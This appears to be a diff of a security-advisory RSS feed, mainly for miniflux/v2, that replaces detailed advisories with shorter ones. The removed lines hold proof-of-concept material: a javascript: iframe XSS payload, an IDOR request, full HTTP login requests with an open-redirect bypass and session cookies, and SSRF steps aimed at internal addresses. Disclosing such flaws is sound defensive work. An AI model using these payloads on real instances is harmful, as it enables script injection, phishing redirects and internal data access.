+      <description>CVE-2026-150341 · CVSS 8.1 (CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H) · CWE-287
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -5972,41 +7437,41 @@ Giuseppe Scrivano (@giuseppe) submitted crun to [Anthropic's OSS Scanner](https:
       <pubDate>Thu, 12 Nov 2026 09:34:20 +0000</pubDate>
     </item>
     <item>
-      <title>[LOW] miniflux/v2 — Password changes did not require the current password or sign out existing sessions</title>
+      <title>[LOW] miniflux/v2 — Password changes did not require the current password or sign out existing sessions (CVE-2026-128330)</title>
       <link>https://github.com/miniflux/v2/security/advisories/GHSA-ch38-3q93-fwg8</link>
-      <description>CVSS 2.7 (CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:N/I:L/A:N) · CWE-613, CWE-620
+      <description>CVE-2026-128330 · CWE-613, CWE-620
 
 Affected:
 - go/miniflux.app/v2 &lt; 2.3.5 (patched: 2.3.5)
 
 ---
 
-### Impact
-
-Before 2.3.5, changing a password in Miniflux had two weaknesses:
-
-- **Existing web sessions were not revoked.** Web sessions last 30 days by default, so someone who had signed in with a leaked password, or who had copied a session cookie, kept access after the owner changed the password. That session could still read the account's data, including credentials saved for integrations, and create API keys or register passkeys. Changing the password did not help the owner recover from a compromise.
-- **The current password was not required.** Anyone with access to a signed-in browser session (stolen cookie, unattended device) could set a new password from the settings page. Administrators could also change their own password from the user edit page without entering the current one.
-
-Exploitation requires an existing authenticated session for the target account. The password change form is protected against CSRF, so it cannot be triggered from another site.
-
-The REST API intentionally does not ask for the current password: requests are authenticated either with the password itself (HTTP Basic authentication, checked on every request) or with an API key, which already grants full access to the account.
-
-### Patches
-
-Fixed in 2.3.5:
-
-- Changing a password signs out the user's other web sessions. On the authentication page, the current session stays signed in but gets a new ID and secret. Password changes through the API, the `-reset-password` command, or the administrator user edit page revoke all of the user's sessions.
-- Username and password settings moved to a dedicated Authentication page, which asks for the current password before setting a new one. Users created through OAuth2 who have no password yet can still set one.
-- Administrators can no longer edit their own account from the user edit page.
-
-API keys, passkeys, and Fever and Google Reader credentials are managed separately and are not revoked when the password changes.
-
-### Workarounds
-
-Upgrade to 2.3.5. On older versions, after changing a password, remove the other sessions from **Settings &gt; Sessions**.
-
-If you suspect your account was compromised, also review and revoke your API keys, passkeys, and Fever and Google Reader credentials.
+### Impact&#13;
+&#13;
+Before 2.3.5, changing a password in Miniflux had two weaknesses:&#13;
+&#13;
+- **Existing web sessions were not revoked.** Web sessions last 30 days by default, so someone who had signed in with a leaked password, or who had copied a session cookie, kept access after the owner changed the password. That session could still read the account's data, including credentials saved for integrations, and create API keys or register passkeys. Changing the password did not help the owner recover from a compromise.&#13;
+- **The current password was not required.** Anyone with access to a signed-in browser session (stolen cookie, unattended device) could set a new password from the settings page. Administrators could also change their own password from the user edit page without entering the current one.&#13;
+&#13;
+Exploitation requires an existing authenticated session for the target account. The password change form is protected against CSRF, so it cannot be triggered from another site.&#13;
+&#13;
+The REST API intentionally does not ask for the current password: requests are authenticated either with the password itself (HTTP Basic authentication, checked on every request) or with an API key, which already grants full access to the account.&#13;
+&#13;
+### Patches&#13;
+&#13;
+Fixed in 2.3.5:&#13;
+&#13;
+- Changing a password signs out the user's other web sessions. On the authentication page, the current session stays signed in but gets a new ID and secret. Password changes through the API, the `-reset-password` command, or the administrator user edit page revoke all of the user's sessions.&#13;
+- Username and password settings moved to a dedicated Authentication page, which asks for the current password before setting a new one. Users created through OAuth2 who have no password yet can still set one.&#13;
+- Administrators can no longer edit their own account from the user edit page.&#13;
+&#13;
+API keys, passkeys, and Fever and Google Reader credentials are managed separately and are not revoked when the password changes.&#13;
+&#13;
+### Workarounds&#13;
+&#13;
+Upgrade to 2.3.5. On older versions, after changing a password, remove the other sessions from **Settings &gt; Sessions**.&#13;
+&#13;
+If you suspect your account was compromised, also review and revoke your API keys, passkeys, and Fever and Google Reader credentials.&#13;
 </description>
       <guid isPermaLink="false">GHSA-ch38-3q93-fwg8</guid>
       <category>LOW</category>
@@ -6101,6 +7566,8 @@ Miniflux's private network filter (`urllib.IsNonPublicIP`), which blocks feed fe
 - `198.18.0.0/15`: RFC 2544 benchmarking range, often used for internal infrastructure
 - `fec0::/10`: deprecated IPv6 site-local
 
+The same filter also covers the media proxy, feed icons, and integrations (`INTEGRATION_ALLOW_PRIVATE_NETWORKS`).
+
 The check runs in the dialer's `Control` callback after DNS resolution, so DNS rebinding was not possible. The problem was only which ranges the filter covered.
 
 ## Impact
@@ -6136,13 +7603,17 @@ Affected:
 
 ### Summary
 
-The HTML sanitizer checked `&lt;iframe src&gt;` against a domain allowlist without checking the URL scheme. An iframe such as `&lt;iframe src="javascript://youtube.com/%0Aalert(document.domain)"&gt;` passed the check and was stored unchanged, with `sandbox="allow-scripts allow-same-origin ..."`.
+The HTML sanitizer accepted `&lt;iframe&gt;` sources based on their host, without checking the URL scheme. An iframe with a crafted `javascript:` URL could pass the check and be stored unchanged, with a `sandbox` attribute that allows scripts.
 
 ### Details
 
-Go's `url.Parse` sets `Host` for any URL with an authority component, whatever the scheme, so `javascript://youtube.com/...` matched the allowlisted `youtube.com`. In a `javascript:` URL, `//youtube.com/` is a line comment and the encoded newline (`%0A`) ends it, so the rest runs as script.
+Go's `url.Parse` sets `Host` for any URL with an authority component, whatever the scheme, so a `javascript:` URL could match an accepted host and still run as script.
 
-Versions 2.0.24 to 2.2.9 also accepted iframe sources on the same host as the entry URL, so the attacker's own domain could be used.
+The accepted hosts depended on the version:
+
+- 2.0.24 to 2.2.9: the same host as the entry URL, so the attacker's own domain could be used.
+- 2.0.35 to 2.3.3: the configured Invidious instance.
+- 2.1.1 to 2.3.3: any domain on the iframe allowlist.
 
 ### Impact
 
@@ -6152,7 +7623,7 @@ The Miniflux web UI is not affected: its Content Security Policy blocks `javascr
 
 ### Patches
 
-Fixed in 2.3.4 by https://github.com/miniflux/v2/commit/3b5a7ee47bb1605e49c59b49075b74fc6e501af3: iframe sources must use `http`, `https`, or a protocol-relative URL. Content is sanitized when an entry is ingested, so entries stored before upgrading are not cleaned.
+Fixed in 2.3.4: iframe sources must use `http`, `https`, or a protocol-relative URL. Content is sanitized when an entry is ingested, so entries stored before upgrading are not cleaned.
 
 ### Credits
 
@@ -6181,25 +7652,11 @@ The equivalent API endpoint (`PUT /v1/enclosures/{enclosureID}`) was not affecte
 
 ### Details
 
-`POST /entry/enclosure/{enclosureID}/save-progression` loaded the enclosure by ID without filtering on the current user, then saved the new progression value.
-
-### Proof of Concept
-
-Logged in as the attacker, using the attacker's own session and CSRF token:
-
-```
-POST /entry/enclosure/{victim_enclosure_id}/save-progression
-Content-Type: application/json
-X-Csrf-Token: {attacker_csrf_token}
-
-{"progression": 55555}
-```
-
-The server returns `201 Created` and updates the other user's enclosure. Because a nonexistent ID returns `404`, the response also shows whether an enclosure ID exists.
+`POST /entry/enclosure/{enclosureID}/save-progression` loaded the enclosure by ID without filtering on the current user, then saved the new progression value. The response also differed when the ID did not exist.
 
 ### Impact
 
-Only affects multi-user instances. An authenticated user can change another user's audio/video resume position. No data is disclosed and no other fields can be modified.
+Only affects multi-user instances. An authenticated user can change another user's audio/video resume position, and can find out whether an enclosure ID exists. No other data is disclosed and no other fields can be modified.
 
 ### Patches
 
@@ -15110,92 +16567,26 @@ To report a security issue in containerd:&#13;
       <link>https://github.com/miniflux/v2/security/advisories/GHSA-m999-j542-5w3r</link>
       <description>CVE-2026-55185 · CWE-601
 
+Affected:
+- go/miniflux.app/v2 &gt;= 2.2.14, &lt; 2.3.1 (patched: 2.3.1)
+
 ---
 
-### Summary&#13;
-The URL restrictions in `miniflux-v2` can be bypassed by attackers, leading to an open redirect vulnerability.&#13;
-&#13;
-### Details&#13;
-&#13;
-Normally, the redirect URL needs to be validated using `IsRelativePath`.&#13;
-&#13;
-&lt;img width="1728" height="1386" alt="QQ20260526-175356-26-1" src="https://github.com/user-attachments/assets/b481845a-8744-41f7-b27a-526c7ac92e03" /&gt;&#13;
-&#13;
-There are some security measures in place, such as requiring relative paths, prohibiting host and schema entries, and rejecting proof-of-concept (PoC) entries like `//fushuling.com`. However, these measures can still be bypassed.&#13;
-&#13;
-&lt;img width="1911" height="804" alt="QQ20260526-175836-26-2" src="https://github.com/user-attachments/assets/90353c7f-7247-4453-a781-159361de13d6" /&gt;&#13;
-&#13;
-For a proof-of-concept (PoC) like `/\fushuling.com`, it lacks host and netloc fields and doesn't start with `//`, but during the actual browser redirection, the backslash is automatically parsed as a forward slash, ultimately redirecting to the external address `https://fushuling.com`, thus bypassing existing protections.&#13;
-&#13;
-I have successfully reproduced the issue locally. For PoCs like `//fushuling.com`, the existing logic successfully detects and resolves to `/unread`, effectively preventing attacks.&#13;
-&#13;
-```&#13;
-POST /login HTTP/1.1&#13;
-Host: 127.0.0.1:8081&#13;
-Content-Length: 92&#13;
-Cache-Control: max-age=0&#13;
-sec-ch-ua: "Not(A:Brand";v="24", "Chromium";v="122"&#13;
-sec-ch-ua-mobile: ?0&#13;
-sec-ch-ua-platform: "Windows"&#13;
-Upgrade-Insecure-Requests: 1&#13;
-Origin: null&#13;
-Content-Type: application/x-www-form-urlencoded&#13;
-User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.57 Safari/537.36&#13;
-Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7&#13;
-Sec-Fetch-Site: same-origin&#13;
-Sec-Fetch-Mode: navigate&#13;
-Sec-Fetch-User: ?1&#13;
-Sec-Fetch-Dest: document&#13;
-Accept-Encoding: gzip, deflate, br&#13;
-Accept-Language: zh-CN,zh;q=0.9&#13;
-Cookie: cw_conversation=eyJhbGciOiJIUzI1NiJ9.eyJzb3VyY2VfaWQiOiI1NTlhZGZkNS0wMTMxLTRjOWUtYjJmMi1kZTQ4YzFmMzUwODMiLCJpbmJveF9pZCI6NTI3NTUsImV4cCI6MTc5MTk3MzU4OCwiaWF0IjoxNzc2NDIxNTg4fQ._8EAAv62saWBzO54yUJCbASbjbrNdMsYEC49blqJwQM; casdoor_session_id=cc333aee41d646565c1bde0bba532991; SSID=EEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEE.KKPgzj5eEsDglYQXFeERpo7F97-phtpOsQL0Sh9e_EA; sid=Q5hex9PpdqFKeVL41zT4W9DqyBnMJhVO; MinifluxSessionID=F5GAIDVFDZVTOTOWBLWKXCRNIE.HUQLKF4BMK42KUAM3N2VK4MA45&#13;
-Connection: close&#13;
-&#13;
-csrf=CYJ2SHTG7AYLMFW6TMTLRR4K54&amp;redirect_url=//fushuling.com&amp;username=admin&amp;password=test123&#13;
-```&#13;
-&#13;
-&lt;img width="1773" height="894" alt="QQ20260526-180410-26-3" src="https://github.com/user-attachments/assets/19e532ad-e366-4eb8-a08e-7b1de02edc7b" /&gt;&#13;
-&#13;
-However, when the attacker specified the redirect URL as `/\fushuling.com`, the URL successfully bypassed the detection and set the location to /\fushuling.com.&#13;
-&#13;
-```&#13;
-POST /login HTTP/1.1&#13;
-Host: 127.0.0.1:8081&#13;
-Content-Length: 92&#13;
-Cache-Control: max-age=0&#13;
-sec-ch-ua: "Not(A:Brand";v="24", "Chromium";v="122"&#13;
-sec-ch-ua-mobile: ?0&#13;
-sec-ch-ua-platform: "Windows"&#13;
-Upgrade-Insecure-Requests: 1&#13;
-Origin: null&#13;
-Content-Type: application/x-www-form-urlencoded&#13;
-User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.57 Safari/537.36&#13;
-Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7&#13;
-Sec-Fetch-Site: same-origin&#13;
-Sec-Fetch-Mode: navigate&#13;
-Sec-Fetch-User: ?1&#13;
-Sec-Fetch-Dest: document&#13;
-Accept-Encoding: gzip, deflate, br&#13;
-Accept-Language: zh-CN,zh;q=0.9&#13;
-Cookie: cw_conversation=eyJhbGciOiJIUzI1NiJ9.eyJzb3VyY2VfaWQiOiI1NTlhZGZkNS0wMTMxLTRjOWUtYjJmMi1kZTQ4YzFmMzUwODMiLCJpbmJveF9pZCI6NTI3NTUsImV4cCI6MTc5MTk3MzU4OCwiaWF0IjoxNzc2NDIxNTg4fQ._8EAAv62saWBzO54yUJCbASbjbrNdMsYEC49blqJwQM; casdoor_session_id=cc333aee41d646565c1bde0bba532991; SSID=EEEEEEEEEEEEEEEEEEEEEEEEEEEEEEEE.KKPgzj5eEsDglYQXFeERpo7F97-phtpOsQL0Sh9e_EA; sid=Q5hex9PpdqFKeVL41zT4W9DqyBnMJhVO; MinifluxSessionID=54R3C5MYFRCW7JVL2WUP5GFW4Z.3FLK5B4S7R3O6ZRACB7A3B2RG5&#13;
-Connection: close&#13;
-&#13;
-csrf=QC7PJNLRRDHSF6OZPXFVPKAXEO&amp;redirect_url=/\fushuling.com&amp;username=admin&amp;password=test123&#13;
-```&#13;
-&lt;img width="1629" height="887" alt="QQ20260526-180606-26-4" src="https://github.com/user-attachments/assets/efe78aca-06ef-4369-83b7-0d7119ac2546" /&gt;&#13;
-&#13;
-In the actual browser redirection, the URL successfully redirected to `https://fushuling.com`, thus bypassing the restrictions and achieving an open redirect attack.&#13;
-&#13;
-&lt;img width="1082" height="621" alt="QQ20260526-180711-26-5" src="https://github.com/user-attachments/assets/0b486f09-8a9b-4d38-8350-d7ca5c51c253" /&gt;&#13;
-&#13;
-&#13;
-### PoC&#13;
-```&#13;
-/\fushuling.com&#13;
-```&#13;
-&#13;
-### Impact&#13;
-Open Redirect&#13;
+### Summary
+
+The post-login redirect validation in Miniflux could be bypassed, leading to an open redirect.
+
+### Details
+
+The `redirect_url` parameter of the login form must be a relative path. The check relied on Go's `url.Parse`, which does not interpret some malformed paths the same way browsers do. A crafted value was accepted as a relative path, while the browser followed it to an external site.
+
+### Impact
+
+An attacker who gets a user to log in through a crafted link can send them to an external site after login, for example for phishing.
+
+### Patches
+
+Fixed in Miniflux 2.3.1.
 </description>
       <guid isPermaLink="false">GHSA-m999-j542-5w3r</guid>
       <category>LOW</category>
@@ -23573,48 +24964,32 @@ Thanks to Lukas May and Michael Leu for reporting this.&#13;
     <item>
       <title>[MEDIUM] miniflux/v2 — Miniflux Media Proxy SSRF via /proxy endpoint allows access to internal network resources (CVE-2026-21885)</title>
       <link>https://github.com/miniflux/v2/security/advisories/GHSA-xwh2-742g-w3wp</link>
-      <description>CVE-2026-21885 · CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N)
+      <description>CVE-2026-21885 · CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N) · CWE-918
 
 Affected:
-- go/miniflux.app/v2 Affected versions: &lt;= 2.2.15 (patched: 2.2.16)
+- go/miniflux.app/v2 &lt; 2.2.16 (patched: 2.2.16)
 
 ---
 
-### Summary&#13;
-Miniflux's media proxy endpoint (`GET /proxy/{encodedDigest}/{encodedURL}`) can be abused to perform Server-Side Request Forgery (SSRF). An authenticated user can cause Miniflux to generate a signed proxy URL for attacker-chosen media URLs embedded in feed entry content, including internal addresses (e.g., localhost, private RFC1918 ranges, or link-local metadata endpoints). Requesting the resulting `/proxy/...` URL makes Miniflux fetch and return the internal response.&#13;
-&#13;
-### Details&#13;
-- **Vulnerable route**: `GET /proxy/{encodedDigest}/{encodedURL}` (accessible without authentication, but requires a server-generated HMAC-signed URL)&#13;
-- **Handler**: `internal/ui/proxy.go` (`(*handler).mediaProxy`)&#13;
-- **Trigger**: entry content is rewritten to proxy media URLs (e.g., `mediaproxy.RewriteDocumentWithAbsoluteProxyURL(...)`), producing signed `/proxy/...` URLs.&#13;
-- **Root cause**: the proxy validates the URL scheme and HMAC signature, but does not restrict target hosts/IPs. As a result, requests to loopback/private/link-local addresses are allowed and fetched by the server.&#13;
-&#13;
-### PoC&#13;
-1) Run Miniflux 2.2.15 with default configuration (media proxy enabled by default: `MEDIA_PROXY_MODE=http-only`).&#13;
-&#13;
-2) Log in with any normal user account.&#13;
-&#13;
-3) Subscribe to a feed you control that contains an entry with an image URL pointing to an internal address reachable from the Miniflux server, e.g.:&#13;
-   - `&lt;img src="http://&lt;internal-target&gt;/secret"&gt;`&#13;
-   (Note: `&lt;internal-target&gt;` must be reachable *from the Miniflux process/network*; in containerized setups, `127.0.0.1` may not refer to the host.)&#13;
-&#13;
-4) Open the entry and locate the rewritten media proxy URL (`/proxy/&lt;encodedDigest&gt;/&lt;encodedURL&gt;`) in the rendered HTML/page source.&#13;
-&#13;
-5) Request the `/proxy/...` URL.&#13;
-Expected (vulnerable): Miniflux fetches the internal URL and returns the internal response (SSRF).&#13;
-&#13;
-### Impact&#13;
-**Type**: SSRF (Server-Side Request Forgery) via media proxy  &#13;
-**Who is impacted**: Miniflux instances with media proxy enabled (default configuration typically enables it for HTTP/mixed content handling).  &#13;
-**Impact**: attackers with a valid Miniflux account can fetch internal resources reachable from the Miniflux server (e.g., localhost services, private network services, and link-local endpoints such as 169.254.169.254), potentially exposing sensitive data.&#13;
-&#13;
-### Suggested CVSS (v3.1)&#13;
-`CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N` (Base 6.5)&#13;
-&#13;
-&#13;
-&#13;
-&#13;
-If you have any questions or run into issues reproducing this, please contact: jeongwoolee340@gmail.com&#13;
+### Summary
+
+The media proxy endpoint (`GET /proxy/{encodedDigest}/{encodedURL}`) could be abused for server-side request forgery (SSRF). An authenticated user could make Miniflux fetch internal addresses through media URLs embedded in feed entries, and read the response.
+
+### Details
+
+Miniflux rewrites media URLs in entry content to signed `/proxy/...` URLs. The proxy validated the URL scheme and signature but did not restrict the target host, so it also fetched loopback, private and link-local addresses.
+
+### Impact
+
+Affects instances with the media proxy enabled, which is the default (`MEDIA_PROXY_MODE=http-only`). An attacker with a Miniflux account can read responses from internal services reachable from the Miniflux server.
+
+### Patches
+
+Fixed in 2.2.16, which refuses private networks by default. Upgrade to 2.2.18 or later: it also checks redirects and the address actually connected to.
+
+### Workarounds
+
+Set `MEDIA_PROXY_MODE=none`, or block outbound traffic from the Miniflux host to internal networks.
 </description>
       <guid isPermaLink="false">GHSA-xwh2-742g-w3wp</guid>
       <category>MEDIUM</category>
